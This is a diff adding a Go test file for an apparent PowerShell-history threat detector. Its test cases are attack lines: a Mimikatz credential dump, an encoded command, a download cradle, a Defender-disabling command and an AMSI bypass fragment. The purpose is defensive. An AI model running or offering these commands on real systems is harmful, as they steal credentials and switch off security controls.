@@ -1,0 +1,71 @@
+package pshistory
+
+import (
+	"testing"
+
+	"github.com/rayk0l/corvus/internal/core"
+)
+
+func TestPatternTableIntegrity(t *testing.T) {
+	for _, pat := range patterns {
+		if pat.re == nil || pat.desc == "" || pat.mitre == "" {
+			t.Fatalf("incomplete pattern: %+v", pat)
+		}
+	}
+}
+
+func TestCriticalPatternsFire(t *testing.T) {
+	cases := []struct {
+		line string
+		want string // substring of expected description
+	}{
+		{"Invoke-Mimikatz -DumpCreds", "Mimikatz"},
+		{"powershell -enc SGVsbG8gd29ybGQgYXQgbGVhc3QyMA==", "Encoded PowerShell"},
+		{"(New-Object Net.WebClient).DownloadFile('http://x','y')", "Download cradle"},
+		{"Set-MpPreference -DisableRealTimeMonitoring $true", "Disable Defender"},
+		{"[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils')", "AMSI bypass"},
+	}
+	for _, tc := range cases {
+		matched := false
+		for _, pat := range patterns {
+			if pat.re.MatchString(tc.line) && contains(pat.desc, tc.want) {
+				matched = true
+				break
+			}
+		}
+		if !matched {
+			t.Errorf("line %q did not produce expected %q finding", tc.line, tc.want)
+		}
+	}
+}
+
+func TestBenignLinesSilent(t *testing.T) {
+	benign := []string{
+		"Get-ChildItem C:\\Users",
+		"git status",
+		"Set-ExecutionPolicy RemoteSigned",
+		"Import-Module AzureAD",
+	}
+	for _, line := range benign {
+		for _, pat := range patterns {
+			if pat.re.MatchString(line) {
+				t.Errorf("benign line flagged by %q: %s", pat.desc, line)
+			}
+		}
+	}
+}
+
+func contains(haystack, needle string) bool {
+	return len(needle) > 0 && indexOf(haystack, needle) >= 0
+}
+
+func indexOf(h, n string) int {
+	for i := 0; i+len(n) <= len(h); i++ {
+		if h[i:i+len(n)] == n {
+			return i
+		}
+	}
+	return -1
+}
+
+var _ = core.RiskInfo
